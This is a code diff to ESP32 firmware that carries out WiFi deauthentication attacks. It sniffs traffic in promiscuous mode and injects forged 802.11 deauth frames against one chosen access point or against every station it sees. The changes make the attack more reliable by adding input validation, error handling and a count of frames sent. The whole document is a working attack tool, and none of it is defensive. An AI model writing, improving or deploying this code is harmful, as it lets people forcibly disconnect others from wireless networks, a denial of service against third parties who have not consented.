@@ -2,6 +2,7 @@
 #include <WiFi.h>
 #include <esp_wifi.h>
 #include <esp32-hal-rgb-led.h>
+#include <stddef.h>
 #include <string.h>
 
 extern "C" esp_err_t esp_wifi_80211_tx(
@@ -9,14 +10,14 @@ extern "C" esp_err_t esp_wifi_80211_tx(
 
 deauth_frame_t deauth_frame;
 int deauth_type = DEAUTH_TYPE_SINGLE;
-int eliminated_stations = 0;
+volatile uint32_t sent_frames = 0;
 int wifi_number = -1;
 uint16_t reason = 7;
 
 volatile uint32_t sniffer_hits = 0;
 static uint8_t target_bssid[6] = {0};
 static uint8_t target_channel = 1;
-static bool deauth_running = false;
+static volatile bool deauth_running = false;
 
 // ---------------------------------------------------------------------------
 // Promiscuous-mode callback. IRAM context — keep it minimal.
@@ -28,7 +29,14 @@ IRAM_ATTR void sniffer(void *buf, wifi_promiscuous_pkt_type_t type)
     if (!deauth_running)
         return;
 
+    if (buf == nullptr || (type != WIFI_PKT_MGMT && type != WIFI_PKT_DATA))
+        return;
+
     const wifi_promiscuous_pkt_t *raw_packet = (wifi_promiscuous_pkt_t *)buf;
+    constexpr size_t MIN_MAC_HEADER_SIZE = offsetof(mac_hdr_t, addr4);
+    if (raw_packet->rx_ctrl.sig_len < MIN_MAC_HEADER_SIZE)
+        return;
+
     const wifi_packet_t *packet = (wifi_packet_t *)raw_packet->payload;
     const mac_hdr_t *mac_header = &packet->hdr;
 
@@ -47,9 +55,10 @@ IRAM_ATTR void sniffer(void *buf, wifi_promiscuous_pkt_type_t type)
         memcpy(deauth_frame.sender, target_bssid, 6);
 
         for (int i = 0; i < NUM_FRAMES_PER_DEAUTH; i++)
-            esp_wifi_80211_tx(WIFI_IF_AP, &deauth_frame, sizeof(deauth_frame), false);
-
-        eliminated_stations++;
+        {
+            if (esp_wifi_80211_tx(WIFI_IF_AP, &deauth_frame, sizeof(deauth_frame), false) == ESP_OK)
+                sent_frames++;
+        }
     }
     else // DEAUTH_TYPE_ALL
     {
@@ -76,9 +85,10 @@ IRAM_ATTR void sniffer(void *buf, wifi_promiscuous_pkt_type_t type)
         memcpy(deauth_frame.sender, mac_header->bssid, 6);
 
         for (int i = 0; i < NUM_FRAMES_PER_DEAUTH; i++)
-            esp_wifi_80211_tx(WIFI_IF_STA, &deauth_frame, sizeof(deauth_frame), false);
-
-        eliminated_stations++;
+        {
+            if (esp_wifi_80211_tx(WIFI_IF_STA, &deauth_frame, sizeof(deauth_frame), false) == ESP_OK)
+                sent_frames++;
+        }
     }
 }
 
@@ -90,7 +100,7 @@ bool init_deauth(int target_wifi_number, int attack_type, uint16_t reason_p, int
     deauth_type = attack_type;
     wifi_number = target_wifi_number;
     reason = reason_p;
-    eliminated_stations = 0;
+    sent_frames = 0;
     sniffer_hits = 0;
 
     deauth_frame.reason = reason;
@@ -110,6 +120,7 @@ bool init_deauth(int target_wifi_number, int attack_type, uint16_t reason_p, int
     {
         memset(target_bssid, 0, 6);
         Serial.println(F("[DEAUTH] WARN: BSSID unavailable (scan cache cleared?)"));
+        return false;
     }
 
     memcpy(deauth_frame.access_point, target_bssid, 6);
@@ -122,12 +133,12 @@ bool init_deauth(int target_wifi_number, int attack_type, uint16_t reason_p, int
     return true;
 }
 
-void start_deauth()
+bool start_deauth()
 {
     if (deauth_running)
-        return;
+        return true;
 
-    eliminated_stations = 0;
+    sent_frames = 0;
     sniffer_hits = 0;
     deauth_running = true;
 
@@ -149,23 +160,41 @@ void start_deauth()
     // Set channel explicitly — the scan results may have moved the radio.
     esp_err_t err = esp_wifi_set_channel(target_channel, WIFI_SECOND_CHAN_NONE);
     Serial.printf("[DEAUTH] set_channel(%u): 0x%x\n", target_channel, (int)err);
+    if (err != ESP_OK)
+    {
+        deauth_running = false;
+        return false;
+    }
 
     err = esp_wifi_set_promiscuous(true);
     Serial.printf("[DEAUTH] set_promiscuous(true): 0x%x\n", (int)err);
     if (err != ESP_OK)
     {
         deauth_running = false;
-        return;
+        return false;
     }
 
     err = esp_wifi_set_promiscuous_filter(&filt);
     Serial.printf("[DEAUTH] set_filter: 0x%x\n", (int)err);
+    if (err != ESP_OK)
+    {
+        esp_wifi_set_promiscuous(false);
+        deauth_running = false;
+        return false;
+    }
 
     err = esp_wifi_set_promiscuous_rx_cb(&sniffer);
     Serial.printf("[DEAUTH] set_rx_cb: 0x%x\n", (int)err);
+    if (err != ESP_OK)
+    {
+        esp_wifi_set_promiscuous(false);
+        deauth_running = false;
+        return false;
+    }
 
     Serial.println(F("[DEAUTH] started"));
     rgbLedWrite(RGB_BUILTIN, 0, 20, 0);
+    return true;
 }
 
 void stop_deauth()
